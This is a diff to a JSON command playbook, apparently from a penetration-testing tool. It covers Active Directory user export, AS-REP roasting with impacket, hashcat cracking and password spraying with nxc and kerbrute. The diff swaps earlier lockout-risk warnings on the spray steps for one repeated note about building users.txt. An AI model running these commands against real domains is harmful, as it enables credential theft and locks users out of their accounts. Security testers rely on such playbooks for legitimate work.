@@ -15571,6 +15571,9 @@
    {
     "text": "Time synced with the DC (step 3) — Kerberos is clock-sensitive",
     "need": "dc"
+   },
+   {
+    "text": "users.txt present — build it on the Loot page under Export for spraying"
    }
   ],
   "commands": [
@@ -15584,7 +15587,8 @@
    },
    {
     "cmd": "impacket-GetNPUsers domain.local/ -usersfile users.txt -dc-ip $DC_IP -no-pass",
-    "explanation": "AS-REP roasting against that user list: accounts with pre-auth disabled hand out a crackable hash with no credential at all"
+    "explanation": "AS-REP roasting against that user list: accounts with pre-auth disabled hand out a crackable hash with no credential at all",
+    "note": "users.txt comes from the Loot page: Export for spraying builds it from your saved credentials plus any usernames you paste in, and \"Copy as file\" gives you a heredoc to run in Kali. Fill it first with the --users-export command, or the list will only contain accounts you already have a credential for — which are the ones least worth spraying."
    }
   ],
   "expected": "GetUserSPNs prints a table of ServicePrincipalName, Name, MemberOf and PasswordLastSet, or \"No entries found!\". The export reports how many users it wrote. GetNPUsers then prints either $krb5asrep$ hashes, or one line per account explaining why not — \"doesn't have UF_DONT_REQUIRE_PREAUTH set\" for normal accounts and KDC_ERR_CLIENT_REVOKED for disabled ones such as Guest and krbtgt.",
@@ -16641,8 +16645,13 @@
   "description": "Accounts with Kerberos pre-auth disabled can be attacked without credentials. Request AS-REP tickets and crack offline.",
   "commands": [
    {
+    "cmd": "nxc ldap $DC_IP -u user -p 'password' -d domain.local --users-export users.txt",
+    "explanation": "Writes every domain user to users.txt — paste it into the Loot spray list too, so the vault keeps the accounts you have no credential for"
+   },
+   {
     "cmd": "impacket-GetNPUsers domain.local/ -dc-ip $DC_IP -usersfile users.txt -no-pass -format hashcat -outputfile asrep.txt",
-    "explanation": "No credential needed - just names. -format hashcat matters, because the default output will not load into hashcat"
+    "explanation": "No credential needed - just names. -format hashcat matters, because the default output will not load into hashcat",
+    "note": "users.txt comes from the Loot page: Export for spraying builds it from your saved credentials plus any usernames you paste in, and \"Copy as file\" gives you a heredoc to run in Kali. Fill it first with the --users-export command, or the list will only contain accounts you already have a credential for — which are the ones least worth spraying."
    },
    {
     "cmd": "hashcat -m 18200 asrep.txt /usr/share/wordlists/rockyou.txt",
@@ -16693,12 +16702,11 @@
   "env": "kali",
   "prereqs": [
    {
-    "text": "A username list in users.txt for the unauthenticated version - from enumeration, or a guessed name list",
-    "need": "domain"
-   },
-   {
     "text": "DC reachable by name and your clock synced with it",
     "need": "dc"
+   },
+   {
+    "text": "users.txt present — build it on the Loot page under Export for spraying"
    }
   ],
   "expected": "For each name you get either a $krb5asrep$23$user@DOMAIN:... line, or \"User <name> doesn't have UF_DONT_REQUIRE_PREAUTH set\". Names that do not exist report KDC_ERR_C_PRINCIPAL_UNKNOWN. hashcat ends Cracked or Exhausted.",
@@ -16741,7 +16749,8 @@
    },
    {
     "cmd": "nxc smb $DC_IP -u users.txt -p 'Password123!' -d domain.local --continue-on-success",
-    "explanation": "One password against every name in users.txt. --continue-on-success is required, or nxc stops at the first valid pair"
+    "explanation": "One password against every name in users.txt. --continue-on-success is required, or nxc stops at the first valid pair",
+    "note": "users.txt comes from the Loot page: Export for spraying builds it from your saved credentials plus any usernames you paste in, and \"Copy as file\" gives you a heredoc to run in Kali. Fill it first with the --users-export command, or the list will only contain accounts you already have a credential for — which are the ones least worth spraying."
    }
   ],
   "links": [
@@ -16788,8 +16797,7 @@
     "need": "cred"
    },
    {
-    "text": "A user list in users.txt from your own enumeration",
-    "need": "domain"
+    "text": "users.txt present — build it on the Loot page under Export for spraying"
    }
   ],
   "expected": "--pass-pol prints Minimum password length, Password history, Lockout threshold, Lockout observation window and Reset account lockout counter. A spray prints one line per user: a plus marker and the username for a valid pair, STATUS_LOGON_FAILURE for a wrong password, STATUS_ACCOUNT_LOCKED_OUT for an account you have just broken.",
@@ -16816,17 +16824,17 @@
    {
     "cmd": "nxc smb $DC_IP -u users.txt -p 'Season2024!' -d domain.local --continue-on-success",
     "explanation": "Season plus year, a common corporate pattern",
-    "note": "One more attempt against every account. Count it against your lockout budget."
+    "note": "users.txt comes from the Loot page: Export for spraying builds it from your saved credentials plus any usernames you paste in, and \"Copy as file\" gives you a heredoc to run in Kali. Fill it first with the --users-export command, or the list will only contain accounts you already have a credential for — which are the ones least worth spraying."
    },
    {
     "cmd": "nxc smb $DC_IP -u users.txt -p 'CompanyName1!' -d domain.local --continue-on-success",
     "explanation": "Company name plus a digit, another common pattern",
-    "note": "One more attempt against every account. Count it against your lockout budget."
+    "note": "users.txt comes from the Loot page: Export for spraying builds it from your saved credentials plus any usernames you paste in, and \"Copy as file\" gives you a heredoc to run in Kali. Fill it first with the --users-export command, or the list will only contain accounts you already have a credential for — which are the ones least worth spraying."
    },
    {
     "cmd": "kerbrute passwordspray -d domain.local users.txt 'Password123!' --dc $DC_IP",
     "explanation": "Spray over Kerberos pre-authentication rather than SMB logons",
-    "note": "Quieter, not safer: failures log 4771 on the DC instead of 4625 on member hosts, but badPwdCount still increments and accounts still lock. Treat it as identical in risk."
+    "note": "users.txt comes from the Loot page: Export for spraying builds it from your saved credentials plus any usernames you paste in, and \"Copy as file\" gives you a heredoc to run in Kali. Fill it first with the --users-export command, or the list will only contain accounts you already have a credential for — which are the ones least worth spraying."
    }
   ]
  },
